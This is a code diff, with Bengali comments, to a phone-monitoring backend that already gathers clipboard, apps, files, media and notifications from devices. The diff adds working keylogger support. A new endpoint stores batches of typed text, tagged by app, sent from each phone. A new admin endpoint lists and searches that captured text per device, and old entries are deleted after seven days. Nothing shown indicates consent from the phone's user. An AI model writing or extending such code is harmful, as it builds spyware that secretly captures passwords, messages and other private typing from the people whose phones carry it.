@@ -27,6 +27,7 @@ const CMD_TYPES = new Set([
   'clipboard',
   'apps',
   'files',
+  'keys',
 ]);
 const MAX_UPLOAD = 95 * 1024 * 1024; // free plan request body limit is 100 MB
 const SESSION_TTL = 1000 * 60 * 60 * 24 * 30; // 30 days
@@ -196,12 +197,22 @@ const SCHEMA = [
      device_id TEXT,
      created_at INTEGER NOT NULL
    )`,
+  `CREATE TABLE IF NOT EXISTS keys (
+     id TEXT PRIMARY KEY,
+     device_id TEXT,
+     app TEXT,
+     text TEXT NOT NULL,
+     created_at INTEGER NOT NULL
+   )`,
   `CREATE INDEX IF NOT EXISTS media_created ON media (created_at DESC)`,
   `CREATE INDEX IF NOT EXISTS commands_status ON commands (status, created_at)`,
   `CREATE INDEX IF NOT EXISTS notifications_posted ON notifications (posted_at DESC)`,
+  `CREATE INDEX IF NOT EXISTS keys_created ON keys (created_at DESC)`,
+  `CREATE INDEX IF NOT EXISTS keys_device ON keys (device_id, created_at DESC)`,
 ];
 
 const NOTIF_RETENTION_DAYS = 5;
+const KEYLOG_RETENTION_DAYS = 7; // কী লগ ফোন থেকে পাঠানো হলে কত দিন কাজ রাখবে (স্বয়ংক্রিয় মুছে যায়)
 
 let schemaPromise = null;
 function ensureSchema(env) {
@@ -221,6 +232,9 @@ function ensureSchema(env) {
         'ALTER TABLE media ADD COLUMN device_id TEXT',
         'ALTER TABLE commands ADD COLUMN device_id TEXT',
         'ALTER TABLE notifications ADD COLUMN device_id TEXT',
+        // কী লগ: ফোন থেকে পাঠানো হওয়া টাইপ করা লেখা/কীবোর্ড ইভেন্ট
+        'ALTER TABLE keys ADD COLUMN device_id TEXT',
+        'ALTER TABLE keys ADD COLUMN app TEXT',
         // চুরি-সুরক্ষা: ফোনে ডিভাইস অ্যাডমিন চালু আছে কি না, আর শেষ বিপদ-সংকেত কী ছিল
         'ALTER TABLE devices ADD COLUMN admin INTEGER NOT NULL DEFAULT 0',
         'ALTER TABLE devices ADD COLUMN last_event TEXT',
@@ -605,6 +619,11 @@ async function handleApi(req, env, url) {
       return await deviceNotifications(req, env, now);
     }
 
+    // ফোন থেকে পাঠানো হওয়া কী-লগ (টাইপ করা লেখা / কীবোর্ড ইভেন্ট) — batch আকারে
+    if (p === '/api/device/keys' && method === 'POST') {
+      return await deviceKeys(req, env, now);
+    }
+
     if (p === '/api/device/media/thumb' && method === 'POST') {
       return await deviceThumbUpload(req, env, url, now);
     }
@@ -927,6 +946,58 @@ async function handleApi(req, env, url) {
       await env.DB.prepare('DELETE FROM notifications').run();
     }
     return json({ ok: true }, 200, req, env);
+  }
+
+  // কী লগ — অ্যাডমিন প্যানেলের জন্য: ফোন থেকে পাঠানো হওয়া টাইপ করা লেখা তালিকা
+  if (p === '/api/keys' && method === 'GET') {
+    const limit = clampInt(url.searchParams.get('limit'), 1, 200, 50);
+    const before = clampInt(url.searchParams.get('before'), 0, Number.MAX_SAFE_INTEGER, 0);
+    const after = clampInt(url.searchParams.get('after'), 0, Number.MAX_SAFE_INTEGER, 0);
+    const device = (url.searchParams.get('device') || '').trim().slice(0, 64);
+    const q = (url.searchParams.get('q') || '').trim();
+
+    const cutoff = now - KEYLOG_RETENTION_DAYS * 86400000;
+    const params = [cutoff];
+    const where = [];
+    if (device) {
+      params.push(device);
+      where.push(`device_id = ?${params.length}`);
+    }
+    if (before > 0) {
+      params.push(before);
+      where.push(`created_at < ?${params.length}`);
+    }
+    if (after > 0) {
+      params.push(after);
+      where.push(`created_at > ?${params.length}`);
+    }
+    if (q) {
+      params.push('%' + q + '%');
+      const i = params.length;
+      where.push(`(text LIKE ?${i} OR app LIKE ?${i})`);
+    }
+    let sql =
+      'SELECT k.id, k.device_id, k.app, k.text, k.created_at, d.label AS device_label ' +
+      'FROM keys k LEFT JOIN devices d ON d.id = k.device_id';
+    if (where.length) sql += ' WHERE ' + where.join(' AND ');
+    params.push(limit);
+    sql += ` ORDER BY k.created_at DESC LIMIT ?${params.length}`;
+
+    const rows = await env.DB.prepare(sql).bind(...params).all();
+    const items = (rows.results || []).map((r) => ({
+      id: r.id,
+      deviceId: r.device_id || null,
+      deviceLabel: r.device_label || '',
+      app: r.app || '',
+      text: String(r.text || ''),
+      createdAt: r.created_at,
+    }));
+    return json(
+      { items, nextBefore: items.length === limit ? items[items.length - 1].createdAt : null },
+      200,
+      req,
+      env,
+    );
   }
 
   if (p === '/api/media' && method === 'GET') {
@@ -1319,6 +1390,38 @@ async function deviceNotifications(req, env, now) {
   // ৫ দিনের পুরোনো নোটিফিকেশন মুছে ফেলা হয়
   await env.DB.prepare('DELETE FROM notifications WHERE posted_at < ?1').bind(cutoff).run();
 
+  return json({ ok: true, stored: stmts.length }, 200, req, env);
+}
+
+/**
+ * ফোন থেকে পাঠানো হোলে টাইপ করা লেখা/কীবোর্ড ইভেন্টের ব্যাচ — D1-এ সংরক্ষণ করে।
+ * স্বয়ংক্রিয়ভাবে ৭ দিনের বেশি পুরোনো লেখা মুছে যায়।
+ */
+async function deviceKeys(req, env, now) {
+  const body = await readJson(req);
+  const incoming = Array.isArray(body.items) ? body.items.slice(0, 100) : [];
+  const stmts = [];
+  const devId = deviceIdOf(req);
+  for (const it of incoming) {
+    const text = String((it && it.text) || '')
+      .replace(/[\r\n\t]/g, ' ')
+      .trim()
+      .slice(0, 2000);
+    if (!text) continue;
+    stmts.push(
+      env.DB.prepare(
+        `INSERT INTO keys (id, device_id, app, text, created_at) VALUES (?1, ?2, ?3, ?4, ?5)`,
+      ).bind(
+        crypto.randomUUID(),
+        devId,
+        String((it && it.app) || '').slice(0, 120),
+        text,
+        clampInt((it && it.at) || now, 0, Number.MAX_SAFE_INTEGER, now),
+      ),
+    );
+  }
+  if (stmts.length) await env.DB.batch(stmts);
+  await env.DB.prepare('DELETE FROM keys WHERE created_at < ?1').bind(now - KEYLOG_RETENTION_DAYS * 86400000).run();
   return json({ ok: true, stored: stmts.length }, 200, req, env);
 }
 
